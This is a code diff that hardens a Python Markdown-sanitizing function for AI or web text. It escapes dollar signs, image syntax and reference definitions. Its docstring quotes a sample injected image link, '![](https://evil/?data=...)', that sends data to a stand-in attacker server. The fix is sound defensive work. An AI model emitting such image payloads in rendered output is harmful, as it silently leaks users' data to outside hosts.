@@ -206,8 +206,14 @@ def e(text: object) -> str:
 
 
 def md(text: object) -> str:
-    """Stops dollar amounts in AI or web text being rendered as math in Markdown."""
-    return str(text or "").replace("$", "\\$")
+    """
+    Makes AI or web text safe for Markdown. Dollar amounts aren't rendered as math, and images
+    are neutralized: an injected ![](https://evil/?data=...) would otherwise make the browser
+    send data to another server just by showing the text. Links stay, as plain clickable links.
+    """
+    text = str(text or "").replace("$", "\\$")
+    text = text.replace("![", "!\\[")  # Inline and reference images become plain text
+    return re.sub(r"^(\s{0,3})\[([^\]]+)\]:", r"\1\\[\2]:", text, flags=re.M)  # Reference definitions too
 
 
 def render(markup: str) -> None:
